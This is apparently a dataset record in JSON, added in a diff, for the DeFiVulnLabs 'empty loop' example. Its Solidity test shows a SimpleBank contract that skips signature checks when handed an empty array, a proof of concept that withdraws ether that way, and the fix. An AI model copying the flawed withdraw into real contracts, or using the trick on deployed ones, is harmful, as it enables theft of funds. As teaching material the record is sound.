@@ -1,0 +1,22 @@
+{
+  "id": "defivuln_empty_loop",
+  "slug": "emptyloop_emptyloop",
+  "vuln_type": "Empty Loop",
+  "protocol_name": "Empty loop",
+  "attack_date": "2026-04-13",
+  "tags": [
+    "DeFiVulnLabs",
+    "defivulnlabs",
+    "vulnerability-example",
+    "solidity"
+  ],
+  "attack_primitives": [],
+  "aliases": [],
+  "description": "Due to insufficient validation, an attacker can simply pass an empty array to bypass the loop and signature verification. Mitigation: Check the number of signatures require(sigs.length > 0, \"No signatures provided\"); REF: https://twitter.com/1nf0s3cpt/status/1673195574215213057 https://twitter.com/akshaysrivastv/status/1648310441058115592 https://dacian.me/exploiting-developer-assumptions#heading-unexpected-empty-inputs",
+  "poc_template": "// SPDX-License-Identifier: MIT\npragma solidity ^0.8.15;\n\nimport \"forge-std/Test.sol\";\nimport \"@openzeppelin/contracts/token/ERC20/IERC20.sol\";\n\n/*\nName: Empty loop issue\n\nDescription:\nDue to insufficient validation, an attacker can simply pass an empty array to bypass the loop and signature verification.\n\nMitigation:  \nCheck the number of signatures  \nrequire(sigs.length > 0, \"No signatures provided\");\n\nREF:\nhttps://twitter.com/1nf0s3cpt/status/1673195574215213057\nhttps://twitter.com/akshaysrivastv/status/1648310441058115592\nhttps://dacian.me/exploiting-developer-assumptions#heading-unexpected-empty-inputs\n*/\ncontract ContractTest is Test {\n    SimpleBank SimpleBankContract;\n\n    function setUp() public {\n        SimpleBankContract = new SimpleBank();\n    }\n\n    function testVulnSignatureValidation() public {\n        payable(address(SimpleBankContract)).transfer(10 ether);\n        address alice = vm.addr(1);\n        vm.startPrank(alice);\n\n        SimpleBank.Signature[] memory sigs = new SimpleBank.Signature[](0); // empty input\n        //sigs[0] = SimpleBank.Signature(\"\", 0, \"\", \"\");\n\n        console.log(\n            \"Before exploiting, Alice's ether balance\",\n            address(alice).balance\n        );\n        SimpleBankContract.withdraw(sigs); // Call the withdraw function of the SimpleBank contract with empty sigs array as the parameter\n\n        console.log(\n            \"Afer exploiting, Alice's ether balance\",\n            address(alice).balance\n        );\n    }\n\n    receive() external payable {}\n}\n\ncontract SimpleBank {\n    struct Signature {\n        bytes32 hash;\n        uint8 v;\n        bytes32 r;\n        bytes32 s;\n    }\n\n    function verifySignatures(Signature calldata sig) public {\n        require(\n            msg.sender == ecrecover(sig.hash, sig.v, sig.r, sig.s),\n            \"Invalid signature\"\n        );\n    }\n\n    function withdraw(Signature[] calldata sigs) public {\n        // Mitigation: Check the number of signatures\n        //require(sigs.length > 0, \"No signatures provided\");\n        for (uint i = 0; i < sigs.length; i++) {\n            Signature calldata signature = sigs[i];\n            // Verify every signature and revert if any of them fails to verify.\n            verifySignatures(signature);\n        }\n        payable(msg.sender).transfer(1 ether);\n    }\n\n    receive() external payable {}\n}",
+  "metadata": {
+    "source_repo": "DeFiVulnLabs",
+    "sol_path": "src/test/empty-loop.sol",
+    "mitigation": "Check the number of signatures require(sigs.length > 0, \"No signatures provided\"); REF: https://twitter.com/1nf0s3cpt/status/1673195574215213057 https://twitter.com/akshaysrivastv/status/1648310441058115592 https://dacian.me/exploiting-developer-assumptions#heading-unexpected-empty-inputs"
+  }
+}
